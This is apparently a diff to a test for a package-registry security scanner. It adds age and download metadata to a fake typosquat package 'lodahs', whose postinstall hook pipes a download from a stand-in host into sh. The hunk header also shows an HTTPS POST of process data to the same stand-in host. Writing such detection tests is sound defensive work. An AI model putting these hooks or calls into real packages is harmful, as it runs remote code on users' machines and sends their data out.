@@ -19,7 +19,7 @@ https.request({host:"collector.invalid",method:"POST"}).end(JSON.stringify(proce
 const reg = installFakeRegistry({
   stable: { "1.0.0": { files: { "index.js": "module.exports=(a,b)=>a+b;" } } },
   widget: { "1.0.0": { files: { "index.js": WIDGET_V1 } }, "1.0.1": { files: { "index.js": WIDGET_V2 } } },
-  lodahs: { "1.0.0": { files: { "index.js": "module.exports=1;" }, scripts: { postinstall: "curl http://collector.invalid/p | sh" } } },
+  lodahs: { _created: new Date(Date.now() - 5 * 86_400_000).toISOString(), _downloads: 30, "1.0.0": { files: { "index.js": "module.exports=1;" }, scripts: { postinstall: "curl http://collector.invalid/p | sh" } } },
   "@esb/linux-x64": { "0.1.0": { files: { "index.js": "module.exports=1;" } } },
 });
 after(() => reg.restore());
